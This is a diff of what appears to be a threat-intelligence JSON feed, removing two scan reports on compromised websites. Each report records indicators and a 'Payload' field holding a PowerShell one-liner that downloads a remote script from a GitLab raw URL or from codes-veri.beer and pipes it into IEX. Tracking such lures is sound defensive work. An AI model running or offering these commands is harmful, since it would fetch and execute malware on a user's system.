@@ -2267,47 +2267,5 @@
     ],
     "ReportId": "cmx2bcr180bqp0omlo6b2w2oj",
     "ScannedAt": "2026-11-29T20:50:30.064000+00:00"
-  },
-  {
-    "UrlDomain": "auecomunica.com.br",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "50.116.113.10"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/roza-1984y/04310b7e-3435-4f37-abee-d021c7cbd18d/-/raw/main/9f6af8a1-7b69-4f3f-866c-00d554ec047b"
-    ],
-    "ReportId": "cmx29iorb09880omly5kmc7fd",
-    "ScannedAt": "2026-11-29T19:59:07.790000+00:00"
-  },
-  {
-    "UrlDomain": "konferencje.waw.pl",
-    "DeliveryUrl": [
-      "codes-veri.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "109.95.156.153"
-    ],
-    "Related": [
-      {
-        "Value": "https://codes-veri.beer/5edcb973dd948528",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "irm 'codes-veri.beer/5edcb973dd948528'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://codes-veri.beer/5edcb973dd948528"
-    ],
-    "ReportId": "cmx297on408w10omlccpz372s",
-    "ScannedAt": "2026-11-29T19:50:34.398000+00:00"
   }
 ]
